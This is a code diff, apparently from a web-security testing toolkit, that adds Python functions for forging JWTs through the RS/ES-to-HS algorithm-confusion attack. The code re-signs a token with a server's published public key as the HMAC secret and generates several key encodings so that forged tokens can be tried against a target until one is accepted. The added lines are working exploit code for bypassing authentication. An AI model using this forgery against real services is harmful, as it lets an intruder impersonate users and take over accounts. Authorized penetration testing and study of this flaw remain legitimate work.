@@ -192,6 +192,57 @@ def forge_alg_none(token: str, claims: dict | None = None) -> str:
     return f"{_json_segment(header)}.{_json_segment(payload)}."
 
 
+# Algorithm prefixes that use a public/private key pair — the class of token vulnerable to RS/ES→HS confusion.
+_ASYM_PREFIXES = ("RS", "PS", "ES")
+
+
+def forge_alg_confusion(token: str, claims: dict | None, public_key, alg: str = "HS256") -> str:
+    """Algorithm-confusion forgery (RS/PS/ES → HS): re-sign an asymmetric-alg JWT as an HMAC token using the
+    server's PUBLIC key as the HMAC secret.
+
+    When a server verifies with a generic ``jwt.verify(token, publicKey)`` that trusts the token's own ``alg``
+    header instead of pinning the expected algorithm, an attacker can switch the header to HS256 and sign with the
+    very public key the server published — the server then HMAC-verifies the forged token with that same key and
+    accepts it. Full token forgery from public material only. ``public_key`` is the PEM text (str) or raw bytes the
+    server exposes (e.g. a JWKS / ``/.well-known`` key); ``claims`` overrides the payload (defaults to the token's
+    own). Raises ``ValueError`` if the token isn't asymmetric or ``alg`` isn't an HS* algorithm."""
+    d = decode_jwt(token)
+    orig = str(d["header"].get("alg", "")).upper()
+    if not orig.startswith(_ASYM_PREFIXES):
+        raise ValueError(f"alg-confusion applies to an asymmetric token (RS*/PS*/ES*), not {orig or 'none'}")
+    alg = alg.upper()
+    if alg not in _HS_ALGS:
+        raise ValueError(f"alg-confusion target must be an HS* algorithm, not {alg}")
+    header = dict(d["header"])
+    header["alg"] = alg
+    payload = claims if claims is not None else d["payload"]
+    h_b64, p_b64 = _json_segment(header), _json_segment(payload)
+    sig = _sign_hs(f"{h_b64}.{p_b64}", alg, public_key)
+    return f"{h_b64}.{p_b64}.{_b64url_encode(sig)}"
+
+
+def alg_confusion_variants(token: str, claims: dict | None, public_key, alg: str = "HS256") -> list[tuple]:
+    """The common public-key byte encodings to try for an RS/ES→HS confusion proof, each as ``(label, token)``.
+
+    Servers differ on exactly what bytes they pass to the HMAC verifier (trailing newline, CRLF vs LF, surrounding
+    whitespace), and the forgery is only accepted when the attacker's HMAC key is byte-identical to the server's.
+    Firing each variant against the target and seeing one accepted confirms the bypass and records which encoding
+    worked. Duplicate encodings are collapsed."""
+    pem = public_key.decode("utf-8", "replace") if isinstance(public_key, (bytes, bytearray)) else str(public_key)
+    lf = pem.replace("\r\n", "\n")
+    out, seen = [], set()
+    for label, key in (("PEM as-is", pem),
+                       ("LF-normalised", lf),
+                       ("trailing newline", lf.rstrip("\n") + "\n"),
+                       ("no trailing newline", lf.rstrip("\n")),
+                       ("stripped", lf.strip())):
+        if key in seen:
+            continue
+        seen.add(key)
+        out.append((label, forge_alg_confusion(token, claims, key, alg)))
+    return out
+
+
 # --------------------------------------------------------------------------- OAuth2 / OIDC analysis
 def analyze_oauth(url: str) -> dict:
     """Heuristically analyse an OAuth2 / OIDC authorization (or redirect) URL for common weaknesses.
